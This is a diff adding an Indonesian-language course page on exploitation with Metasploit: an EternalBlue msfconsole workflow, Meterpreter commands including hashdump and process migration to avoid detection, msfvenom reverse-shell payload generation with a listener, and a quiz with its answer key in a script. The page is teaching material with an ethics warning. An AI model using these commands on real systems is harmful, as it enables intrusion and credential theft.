@@ -1,0 +1,215 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Modul 20: Exploitation &amp; Metasploit — CyberSec Academy</title>
+  <meta name="description" content="Modul 20: Exploitation — anatomi exploit vs payload, Metasploit Framework, workflow, Meterpreter, post-exploitation, dan memahami CVE untuk memilih exploit." />
+  <link rel="stylesheet" href="../css/style.css" />
+  <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>💥</text></svg>" />
+</head>
+<body>
+
+<nav class="navbar">
+  <a href="../index.html" class="brand"><span class="logo">🛡️</span><span>CyberSec Academy</span></a>
+  <div class="nav-links">
+    <a href="../index.html">Beranda</a>
+    <a href="../index.html#modul">Modul</a>
+    <a href="../cheatsheets.html">Cheatsheets</a>
+    <a href="../praktik/index.html">Praktik</a>
+    <span class="progress-chip" id="progressChip">📊 0% selesai</span>
+  </div>
+</nav>
+
+<header class="module-hero">
+  <div class="mh-num">MODUL 20 · 💥</div>
+  <h1>Exploitation &amp; Metasploit</h1>
+  <p class="mh-desc">Setelah recon menemukan celah, saatnya exploit. Pahami anatomi exploit vs payload, kuasai Metasploit Framework (tool exploitation paling populer), Meterpreter, dan post-exploitation — selalu di lab sendiri.</p>
+</header>
+
+<div class="module-content">
+
+  <div class="info-box danger">
+    <div class="info-box-title">🚨 Etika</div>
+    <p>Exploitation HANYA di lab milik sendiri (Metasploitable, DVWA, HackTheBox/TryHackMe). Mengeksploitasi sistem orang lain tanpa izin tertulis = tindak pidana.</p>
+  </div>
+
+  <h2>1. Pengantar Exploitation</h2>
+  <p><strong>Exploitation</strong> adalah tahap memanfaatkan kerentanan yang ditemukan saat recon untuk <strong>mendapatkan akses</strong> ke sistem target. Exploit yang berhasil biasanya memberi kita <strong>shell</strong> (kendali command-line) di mesin target.</p>
+
+  <h2>2. Anatomi Exploit: Payload vs Exploit</h2>
+  <p>Dua istilah yang sering tertukar:</p>
+  <ul>
+    <li><strong>Exploit</strong> — kode yang memanfaatkan <strong>kerentanan spesifik</strong> untuk masuk (misal buffer overflow di service X).</li>
+    <li><strong>Payload</strong> — kode yang <strong>dijalankan setelah exploit berhasil</strong> (misal shell reverse, meterpreter).</li>
+  </ul>
+  <p>Analogi: <em>exploit</em> adalah kunci untuk membuka pintu (kerentanan), <em>payload</em> adalah apa yang kamu bawa masuk setelah pintu terbuka. Keduanya sering dipakai bersamaan.</p>
+  <table class="net-table">
+    <tr><th>Jenis Payload</th><th>Keterangan</th></tr>
+    <tr><td>Reverse shell</td><td>Target menghubungi kita (bagus untuk lewati NAT/firewall)</td></tr>
+    <tr><td>Bind shell</td><td>Kita yang menghubungi target (target buka port)</td></tr>
+    <tr><td>Meterpreter</td><td>Payload canggih Metasploit (in-memory, banyak modul)</td></tr>
+  </table>
+
+  <h2>3. Metasploit Framework</h2>
+  <p><strong>Metasploit</strong> adalah framework exploitation yang berisi ribuan exploit, payload, dan modul post-exploitation siap pakai. Komponennya:</p>
+  <ul>
+    <li><strong>msfconsole</strong> — interface utama (interaktif).</li>
+    <li><strong>Modules</strong> — exploits, payloads, auxiliary (scanner), post, encoders.</li>
+    <li><strong>Meterpreter</strong> — payload pasca-exploitasi yang kuat.</li>
+  </ul>
+
+  <h2>4. Workflow Metasploit</h2>
+  <p>Alur standar di <code class="inline">msfconsole</code>:</p>
+  <div class="code-block"><div class="code-header"><span class="code-lang">msfconsole — alur dasar</span><button class="code-copy">📋 Copy</button></div><pre>msfconsole                       # buka konsol
+
+search ms17-010                  # cari exploit (EternalBlue)
+use exploit/windows/smb/ms17_010_eternalblue
+
+show options                     # lihat parameter yang harus diisi
+set RHOSTS 192.168.1.50          # target
+set LHOST 192.168.1.10           # IP kita (untuk reverse payload)
+set PAYLOAD windows/x64/meterpreter/reverse_tcp
+
+exploit                          # jalankan!</pre></div>
+  <div class="info-box info">
+    <div class="info-box-title">🔍 LHOST vs RHOST</div>
+    <p><strong>RHOST(S)</strong> = target yang diserang. <strong>LHOST</strong> = IP kita sendiri, tempat target "menelepon balik" (untuk reverse payload). Pastikan LHOST bisa dijangkau target.</p>
+  </div>
+
+  <h2>5. Meterpreter</h2>
+  <p>Setelah exploit sukses, biasanya kamu dapat sesi <strong>Meterpreter</strong> — payload yang berjalan <strong>di memori</strong> (tanpa tulis file ke disk, sulit terdeteksi) dengan banyak perintah:</p>
+  <div class="code-block"><div class="code-header"><span class="code-lang">meterpreter — perintah umum</span><button class="code-copy">📋 Copy</button></div><pre>sysinfo            # info sistem target
+getuid             # user saat ini
+getsystem          # coba naik ke SYSTEM (Windows)
+hashdump           # dump hash password Windows
+shell              # jatuh ke shell OS biasa
+upload / download  # transfer file
+screenshot         # tangkap layar target
+migrate <pid>      # pindah ke proses lain (hindari deteksi)</pre></div>
+
+  <h2>6. Post-Exploitation</h2>
+  <p>Setelah dapat akses, tujuannya:</p>
+  <ol>
+    <li><strong>Enumeration</strong> — petakan sistem (user, network, service).</li>
+    <li><strong>Privilege escalation</strong> — naik ke admin/SYSTEM (dibahas di Modul 21).</li>
+    <li><strong>Persistence</strong> — pasang backdoor agar bisa masuk lagi.</li>
+    <li><strong>Lateral movement</strong> — pindah ke sistem lain di jaringan.</li>
+    <li><strong>Data exfiltration</strong> — ambil data target (tujuan akhir penyerang).</li>
+  </ol>
+
+  <h2>7. Memahami CVE &amp; Memilih Exploit</h2>
+  <p><strong>CVE</strong> (Common Vulnerabilities and Exposures) adalah ID standar untuk kerentanan (misal <code class="inline">CVE-2017-0144</code> = EternalBlue). Saat menemukan versi service usang, cari CVE-nya lalu cek exploit:</p>
+  <div class="code-block"><div class="code-header"><span class="code-lang">bash — cari exploit dari CVE</span><button class="code-copy">📋 Copy</button></div><pre># Cari exploit lokal di Kali
+searchsploit eternalblue
+searchsploit --cve CVE-2017-0144
+
+# Atau di dalam msfconsole
+search cve:2017-0144</pre></div>
+  <div class="info-box warning">
+    <div class="info-box-title">⚠️ Pilih Exploit dengan Hati-hati</div>
+    <p>Exploit yang salah bisa <strong>crash service target</strong> atau gagal total. Selalu baca <code class="inline">show info</code>, pastikan versi target cocok, dan lebih aman di lab yang bisa di-reset.</p>
+  </div>
+
+  <h2>8. Tutorial Praktik</h2>
+  <ol>
+    <li>Setup <strong>Metasploitable 2</strong> (VM yang sengaja rentan).</li>
+    <li>Scan dengan nmap, identifikasi service rentan (misal vsftpd 2.3.4 backdoor).</li>
+    <li>Exploit dengan Metasploit, dapatkan shell/Meterpreter.</li>
+    <li>Latih post-exploitation: enum, hashdump, escalate (jika bisa).</li>
+  </ol>
+
+  <h2>9. Referensi &amp; Sumber</h2>
+  <ul>
+    <li><strong>Metasploit Unleashed</strong> — <code class="inline">https://www.offsec.com/metasploit-unleashed/</code></li>
+    <li><strong>Exploit-DB</strong> — <code class="inline">https://www.exploit-db.com</code></li>
+    <li><strong>Metasploitable</strong> — <code class="inline">https://docs.rapid7.com/metasploit/metasploitable-2/</code></li>
+  </ul>
+
+
+  <h2>MSFvenom &amp; Payload Generation</h2>
+  <p><strong>msfvenom</strong> membuat payload mandiri (untuk uji di lab / riset AV):</p>
+  <div class="code-block"><div class="code-header"><span class="code-lang">bash — generate payload</span><button class="code-copy">📋 Copy</button></div><pre># Reverse shell Windows
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.1.10 LPORT=4444 -f exe -o payload.exe
+
+# Reverse shell Linux
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=192.168.1.10 LPORT=4444 -f elf -o shell.elf</pre></div>
+  <p>Untuk menerima koneksi balik, siapkan <strong>handler</strong>:</p>
+  <div class="code-block"><div class="code-header"><span class="code-lang">msfconsole — multi/handler</span><button class="code-copy">📋 Copy</button></div><pre>use exploit/multi/handler
+set PAYLOAD windows/x64/meterpreter/reverse_tcp
+set LHOST 192.168.1.10
+set LPORT 4444
+exploit -j</pre></div>
+  <div class="info-box warning">
+    <div class="info-box-title">⚠️ Catatan AV/EDR</div>
+    <p>Payload default mudah terdeteksi antivirus. Di lingkungan nyata, kamu perlu <strong>encoders</strong> &amp; teknik evasion — ini domain red team lanjutan. Di lab, mulai dari yang sederhana dulu.</p>
+  </div>
+
+  <button class="complete-btn" id="completeBtn">✅ Tandai Modul Selesai</button>
+
+  <div class="quiz-container" data-slug="20-metasploit" id="quiz20">
+    <h3>📝 Kuis Modul 20</h3>
+    <p class="quiz-intro">Jawab 5 soal berikut (minimal 3 benar / 60% untuk lulus).</p>
+
+    <div class="quiz-question">
+      <div class="q-text">1. Perbedaan exploit dan payload adalah…</div>
+      <label class="quiz-option"><input type="radio" name="q1" value="a"> Sama saja</label>
+      <label class="quiz-option"><input type="radio" name="q1" value="b"> Exploit memanfaatkan kerentanan, payload adalah kode yang dijalankan setelahnya</label>
+      <label class="quiz-option"><input type="radio" name="q1" value="c"> Payload memanfaatkan kerentanan, exploit dijalankan setelahnya</label>
+      <label class="quiz-option"><input type="radio" name="q1" value="d"> Keduanya hanya untuk scanning</label>
+    </div>
+
+    <div class="quiz-question">
+      <div class="q-text">2. Payload di mana target "menelepon balik" ke penyerang disebut…</div>
+      <label class="quiz-option"><input type="radio" name="q2" value="a"> Bind shell</label>
+      <label class="quiz-option"><input type="radio" name="q2" value="b"> Reverse shell</label>
+      <label class="quiz-option"><input type="radio" name="q2" value="c"> Encoder</label>
+      <label class="quiz-option"><input type="radio" name="q2" value="d"> Scanner</label>
+    </div>
+
+    <div class="quiz-question">
+      <div class="q-text">3. Di Metasploit, parameter yang menunjuk IP target adalah…</div>
+      <label class="quiz-option"><input type="radio" name="q3" value="a"> LHOST</label>
+      <label class="quiz-option"><input type="radio" name="q3" value="b"> RHOSTS</label>
+      <label class="quiz-option"><input type="radio" name="q3" value="c"> PAYLOAD</label>
+      <label class="quiz-option"><input type="radio" name="q3" value="d"> PORT</label>
+    </div>
+
+    <div class="quiz-question">
+      <div class="q-text">4. Payload Metasploit yang berjalan di memori (tanpa tulis file) dan punya banyak modul adalah…</div>
+      <label class="quiz-option"><input type="radio" name="q4" value="a"> Meterpreter</label>
+      <label class="quiz-option"><input type="radio" name="q4" value="b"> Netcat</label>
+      <label class="quiz-option"><input type="radio" name="q4" value="c"> Nmap</label>
+      <label class="quiz-option"><input type="radio" name="q4" value="d"> Wireshark</label>
+    </div>
+
+    <div class="quiz-question">
+      <div class="q-text">5. CVE-2017-0144 adalah identifikasi standar untuk kerentanan…</div>
+      <label class="quiz-option"><input type="radio" name="q5" value="a"> Heartbleed</label>
+      <label class="quiz-option"><input type="radio" name="q5" value="b"> EternalBlue (MS17-010)</label>
+      <label class="quiz-option"><input type="radio" name="q5" value="c"> Shellshock</label>
+      <label class="quiz-option"><input type="radio" name="q5" value="d"> Log4Shell</label>
+    </div>
+
+    <button class="quiz-btn">Periksa Jawaban</button>
+    <div class="quiz-result"></div>
+  </div>
+
+  <div class="module-nav">
+    <a href="19-recon-nmap.html"><span class="nav-dir">← Sebelumnya</span><span class="nav-title">Reconnaissance (Nmap)</span></a>
+    <a href="21-privesc.html" class="next"><span class="nav-dir">Berikutnya →</span><span class="nav-title">Privilege Escalation</span></a>
+  </div>
+
+</div>
+
+<footer class="footer">
+  <p>🛡️ CyberSec Academy — Modul 20. Lanjut ke Modul 21 untuk Privilege Escalation.</p>
+</footer>
+
+<script src="../js/app.js"></script>
+<script>
+  initQuiz('quiz20', ['b', 'b', 'b', 'a', 'b']);
+  initCompleteButton('20-metasploit');
+</script>
+</body>
+</html>
